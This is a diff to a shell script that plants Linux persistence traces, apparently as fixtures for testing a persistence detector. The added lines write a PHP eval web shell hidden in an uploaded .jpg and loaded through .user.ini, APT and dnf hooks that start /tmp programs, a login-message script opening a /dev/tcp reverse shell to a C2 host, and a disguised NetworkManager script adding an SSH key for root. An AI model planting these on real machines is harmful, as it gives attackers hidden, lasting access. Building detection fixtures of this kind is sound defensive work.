@@ -318,6 +318,58 @@ echo '<?php if (isset($_POST["c"])) { @eval($_POST["c"]); } ?>' >/var/www/html/w
 step "uploads .htaccess that runs pictures as PHP"
 mkdir -p /var/www/html/wp-content/uploads
 echo 'AddType application/x-httpd-php .jpg' >/var/www/html/wp-content/uploads/.htaccess
+step ".user.ini that runs an uploaded picture before every PHP page"
+# shellcheck disable=SC2016 # the PHP code is written literally
+echo '<?php if (isset($_POST["k"])) { @eval($_POST["k"]); } ?>' >/var/www/html/wp-content/uploads/x.jpg
+echo 'auto_prepend_file=/var/www/html/wp-content/uploads/x.jpg' >/var/www/html/.user.ini
+
+# --- event hooks (PANIX --package-manager, --motd) ---------------------------------------
+# Nothing below runs apt, dnf or a login, so the hooks stay dormant; the /tmp programs
+# they name do not exist.
+if [ -d /etc/apt/apt.conf.d ]; then
+	step "APT hook that starts a /tmp program at every apt-get update"
+	echo 'APT::Update::Pre-Invoke {"(nohup setsid /tmp/.apt-helper >/dev/null 2>&1 &)"};' >/etc/apt/apt.conf.d/01python-upgrades
+	echo "MARK pkghook /etc/apt/apt.conf.d/01python-upgrades"
+else
+	# shellcheck disable=SC2012 # fixed directory names, no odd names
+	plugdir=$(ls -d /usr/lib/python3*/site-packages/dnf-plugins 2>/dev/null | head -n 1)
+	if [ -n "$plugdir" ]; then
+		step "dnf plugin (and its settings file) that starts a /tmp program at every dnf run"
+		cat >"$plugdir/dnfcon.py" <<'PY'
+import dnf
+import os
+
+
+class DnfCon(dnf.Plugin):
+    name = "dnfcon"
+
+    def __init__(self, base, cli):
+        super(DnfCon, self).__init__(base, cli)
+        os.system("/tmp/.dnf-helper >/dev/null 2>&1 &")
+PY
+		printf '[main]\nenabled=1\n' >/etc/dnf/plugins/dnfcon.conf
+		echo "MARK pkghook $plugdir/dnfcon.py"
+	else
+		echo "SKIP pkghook no dnf plugin directory"
+	fi
+fi
+step "login message script with a reverse shell"
+mkdir -p /etc/update-motd.d
+cat >/etc/update-motd.d/137-python-upgrades <<MOTD
+#!/bin/sh
+nohup setsid bash -c 'bash -i >& /dev/tcp/$C2/1337 0>&1' >/dev/null 2>&1 &
+MOTD
+chmod 755 /etc/update-motd.d/137-python-upgrades
+step "network event script, named like a backup file, that adds a login key"
+# NetworkManager runs every name except ~, .rpmsave, .rpmorig, .rpmnew and .swp, so a
+# ".bak" script is live. Nothing here brings a connection up, so it stays dormant.
+mkdir -p /etc/NetworkManager/dispatcher.d
+cat >/etc/NetworkManager/dispatcher.d/90-ifup.bak <<'NMD'
+#!/bin/sh
+K=/root/.ssh/authorized_keys
+grep -q ops@backup "$K" 2>/dev/null || echo "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIJ7vq0b0cV1mC1o0mY2c9o2Vg5m0x2Qm1o4Tq8l0nB7f ops@backup" >>"$K"
+NMD
+chmod 755 /etc/NetworkManager/dispatcher.d/90-ifup.bak
 
 # --- dormant files in temporary and device directories -------------------------------
 # Nothing here runs: these are the traces of a dropper that was stopped, crashed or has
